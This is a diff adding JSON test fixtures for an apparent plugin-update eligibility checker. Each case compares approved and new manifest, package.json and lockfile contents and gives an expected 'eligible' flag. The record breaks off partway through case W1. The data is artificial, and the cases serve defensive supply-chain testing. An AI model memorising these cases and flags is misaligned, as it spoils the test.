@@ -1,0 +1,499 @@
+[
+ {
+  "name": "T1-legit-all-bump",
+  "approved_archive": "T0-approved",
+  "why": "the version rises in the manifest (and in package.json and the lockfile that follows it)",
+  "eligible": true,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T2-manifest-only",
+  "approved_archive": "T0-approved",
+  "why": "the version rises in the manifest (and in package.json and the lockfile that follows it)",
+  "eligible": true,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  }
+ },
+ {
+  "name": "T3-pkg-bump-manifest-same",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T4-lock-only-bump",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T5-lock-dep-version",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}, \"node_modules/foo\": {\"version\": \"1.0.9\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.9.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T6-lock-root-extra-key",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\", \"hasInstallScript\": true}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T7-lock-root-dev-dep",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\", \"devDependencies\": {\"evil\": \"1.0.0\"}}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T8-lock-new-package",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}, \"node_modules/evil\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/evil/-/evil-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T9-lock-root-nonstring",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": {\"x\": 1}}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "T10-lock-top-nonstring",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": {\"x\": 1}}"
+  }
+ },
+ {
+  "name": "T11-lock-root-ver-differs-pkg",
+  "approved_archive": "T0-approved",
+  "why": "a lockfile or package.json that changes more than the version, or a version that does not follow",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.1\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"9.9.9\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.1\"}"
+  }
+ },
+ {
+  "name": "W1-pkg-whitespace-only",
+  "approved_archive": "T0-approved",
+  "why": "package.json differs in bytes and the version did not rise",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}",
+   "package-lock.json": "{\"name\": \"evil\", \"lockfileVersion\": 3, \"requires\": true, \"packages\": {\"\": {\"name\": \"evil\", \"dependencies\": {\"foo\": \"^1.0.0\"}, \"version\": \"1.0.0\"}, \"node_modules/foo\": {\"version\": \"1.0.0\", \"resolved\": \"https://registry.npmjs.org/foo/-/foo-1.0.0.tgz\", \"integrity\": \"sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\"}}, \"version\": \"1.0.0\"}"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import foo from 'foo';\nexport const run = () => foo();\n",
+   "package.json": "{\n    \"name\": \"evil\",\n    \"dependencies\": {\n        \"foo\": \"^1.0.0\"\n    },\n    \"version\": \"1.0.0\"\n}",
